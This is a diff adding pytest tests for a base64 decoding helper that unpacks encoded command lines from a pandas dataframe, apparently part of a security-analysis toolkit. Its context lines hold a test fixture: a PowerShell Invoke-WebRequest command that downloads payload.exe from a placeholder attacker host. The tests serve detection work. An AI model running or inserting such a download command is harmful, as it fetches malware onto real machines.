@@ -237,6 +237,24 @@ if __name__ == "__main__":
     print("bye")
 
 
+@pytest.mark.parametrize("missing", [None, float("nan"), pd.NA])
+def test_unpack_df_skips_missing_values(missing):
+    encoded = base64.b64encode(_TWO_PAD_COMMAND.encode()).decode()
+    input_df = pd.DataFrame({"cmd": [missing, encoded, "dir"]}, dtype="object")
+    result_df = b64.unpack_df(data=input_df, column="cmd")
+    assert result_df["decoded_string"].tolist() == [_TWO_PAD_COMMAND]
+    assert result_df["src_index"].tolist() == [1]
+
+
+@pytest.mark.parametrize("column", ["Command Line", "_cmd", "class"])
+def test_unpack_df_accepts_any_column_name(column):
+    encoded = base64.b64encode(_TWO_PAD_COMMAND.encode()).decode()
+    input_df = pd.DataFrame({column: [encoded, "dir"]})
+    result_df = b64.unpack_df(data=input_df, column=column)
+    assert result_df["decoded_string"].tolist() == [_TWO_PAD_COMMAND]
+    assert result_df[column].tolist() == [encoded]
+
+
 _NESTED_COMMAND = "Invoke-WebRequest http://evil.example/payload.exe"
 _UNDECODABLE_TOKEN = "NotBase64ButLongEnoughToMatchTheSearchPattern"
 
